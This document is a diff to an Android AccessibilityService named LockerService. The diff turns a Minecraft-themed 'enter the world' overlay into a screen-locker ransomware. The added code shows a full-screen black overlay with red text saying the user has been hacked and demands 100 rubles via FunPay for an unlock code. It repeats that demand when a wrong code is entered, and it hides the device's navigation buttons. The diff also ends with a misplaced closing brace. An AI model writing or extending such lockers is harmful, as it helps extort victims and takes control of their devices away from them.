@@ -2,6 +2,7 @@ package com.example.locker;
 
 import android.accessibilityservice.AccessibilityService;
 import android.content.Context;
+import android.graphics.Color;
 import android.graphics.PixelFormat;
 import android.os.Build;
 import android.view.Gravity;
@@ -53,25 +54,39 @@ public class LockerService extends AccessibilityService {
 
         LinearLayout layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
-        layout.setBackgroundColor(0xFF3C8527); // Цвет Minecraft
-        layout.setPadding(60, 200, 60, 60);
+        layout.setBackgroundColor(0xFF000000); // Черный фон
+        layout.setPadding(60, 150, 60, 60);
         layout.setGravity(Gravity.CENTER_HORIZONTAL);
 
+        // Заголовок "Ха-ха"
         TextView title = new TextView(this);
-        title.setText("ВХОД В МИР");
+        title.setText("ХА-ХА, ТЫ ВЗЛОМАН!");
         title.setTextSize(30);
-        title.setTextColor(0xFFFFFFFF);
+        title.setTextColor(0xFFFF0000); // Красный цвет
         title.setGravity(Gravity.CENTER);
+        title.setPadding(0, 0, 0, 50);
 
+        // Текст про выкуп
+        TextView ransomText = new TextView(this);
+        ransomText.setText("Чтобы получить код разблокировки, оплати 100 рублей на FunPay.\n\nКод придет после оплаты.");
+        ransomText.setTextSize(18);
+        ransomText.setTextColor(0xFFFFFFFF);
+        ransomText.setGravity(Gravity.CENTER);
+        ransomText.setPadding(0, 0, 0, 50);
+
+        // Поле ввода
         EditText input = new EditText(this);
-        input.setHint("Введи секретный код");
+        input.setHint("Введи код");
         input.setTextColor(0xFFFFFFFF);
         input.setHintTextColor(0xFFAAAAAA);
+        input.setGravity(Gravity.CENTER);
 
+        // Кнопка разблокировки
         Button btn = new Button(this);
-        btn.setText("ВОЙТИ В ИГРУ");
+        btn.setText("РАЗБЛОКИРОВАТЬ");
 
         layout.addView(title);
+        layout.addView(ransomText);
         layout.addView(input);
         layout.addView(btn);
 
@@ -84,7 +99,7 @@ public class LockerService extends AccessibilityService {
                 }
             } else {
                 input.setText("");
-                Toast.makeText(this, "Неверный код", Toast.LENGTH_SHORT).show();
+                Toast.makeText(this, "Неверный код! Плати 100 руб.", Toast.LENGTH_SHORT).show();
             }
         });
 
@@ -92,6 +107,7 @@ public class LockerService extends AccessibilityService {
         try {
             windowManager.addView(lockView, params);
             
+            // Скрываем кнопки навигации (Домой, Назад)
             lockView.setSystemUiVisibility(
                     View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
                     | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
@@ -112,4 +128,4 @@ public class LockerService extends AccessibilityService {
             lockView = null;
         }
     }
-}
+                }
